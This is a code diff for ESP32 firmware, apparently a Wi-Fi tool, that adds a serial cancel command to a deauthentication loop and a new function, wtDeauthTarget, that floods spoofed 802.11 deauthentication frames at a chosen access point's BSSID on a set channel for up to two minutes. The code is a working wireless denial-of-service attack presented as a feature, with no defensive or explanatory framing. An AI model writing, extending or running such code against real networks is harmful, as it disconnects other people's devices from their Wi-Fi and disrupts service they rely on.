@@ -103,6 +103,24 @@ int wtSpectrumBusiest(const uint8_t levels[WT_SPECTRUM_WIFI_CHANNELS]) {
     return best;
 }
 
+// Non-blocking serial line reader for host cancel tokens (e.g. "brkdeauth").
+static bool wtPollSerialToken(const char *token, char *buf, size_t bufSize, size_t &len) {
+    while (Serial.available()) {
+        char ch = (char)Serial.read();
+        if (ch == '\n' || ch == '\r') {
+            if (len > 0) {
+                buf[len] = '\0';
+                bool matched = (strcmp(buf, token) == 0);
+                len = 0;
+                if (matched) return true;
+            }
+        } else if (len + 1 < bufSize) {
+            buf[len++] = ch;
+        }
+    }
+    return false;
+}
+
 bool wtDeauthChannel(uint8_t channel, uint16_t seconds, unsigned long &outFrames) {
     outFrames = 0;
     if (channel < 1 || channel > WT_SPECTRUM_WIFI_CHANNELS) return false;
@@ -151,7 +169,10 @@ bool wtDeauthChannel(uint8_t channel, uint16_t seconds, unsigned long &outFrames
     const uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
     unsigned long deadline = millis() + (unsigned long)seconds * 1000UL;
     int slot = 0;
+    char brkBuf[24] = {0};
+    size_t brkLen = 0;
     while ((long)(millis() - deadline) < 0) {
+        if (wtPollSerialToken("brkdeauth", brkBuf, sizeof(brkBuf), brkLen)) break;
         const uint8_t *bssid = targetCount ? targets[slot % targetCount] : broadcast;
         slot++;
         memcpy(&deauth_frame[4], broadcast, 6); // destination: broadcast client
@@ -160,6 +181,49 @@ bool wtDeauthChannel(uint8_t channel, uint16_t seconds, unsigned long &outFrames
         send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
         outFrames += 3;                         // send_raw_frame sends three copies
         vTaskDelay(pdMS_TO_TICKS(2));
+    }
+
+    wifi_complete_cleanup(true);
+    return true;
+}
+
+bool wtDeauthTarget(const uint8_t bssid[6], uint8_t channel, uint16_t seconds, unsigned long &outFrames) {
+    outFrames = 0;
+    if (bssid == nullptr || channel < 1 || channel > WT_SPECTRUM_WIFI_CHANNELS) return false;
+    if (seconds < 1) seconds = 1;
+    if (seconds > 120) seconds = 120;
+
+    cleanlyStopWebUiForWiFiFeature();
+    wifi_complete_cleanup(true);
+    if (!WiFi.mode(WIFI_MODE_APSTA)) {
+        Serial.println("[wt] deauthap: WiFi APSTA mode failed");
+        return false;
+    }
+    vTaskDelay(pdMS_TO_TICKS(100));
+    wifiAllowFull24GHzBand();
+    esp_wifi_set_storage(WIFI_STORAGE_RAM);
+
+    esp_err_t err = esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+    if (err != ESP_OK) {
+        Serial.printf("[wt] deauthap: set_channel(%u): %s\n", channel, esp_err_to_name(err));
+        wifi_complete_cleanup(true);
+        return false;
+    }
+    vTaskDelay(pdMS_TO_TICKS(20));
+
+    memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
+    const uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    unsigned long deadline = millis() + (unsigned long)seconds * 1000UL;
+    char brkBuf[24] = {0};
+    size_t brkLen = 0;
+    while ((long)(millis() - deadline) < 0) {
+        if (wtPollSerialToken("brkdeauth", brkBuf, sizeof(brkBuf), brkLen)) break;
+        memcpy(&deauth_frame[4], broadcast, 6);
+        memcpy(&deauth_frame[10], bssid, 6);
+        memcpy(&deauth_frame[16], bssid, 6);
+        send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
+        outFrames += 3;
+        vTaskDelay(pdMS_TO_TICKS(5));
     }
 
     wifi_complete_cleanup(true);
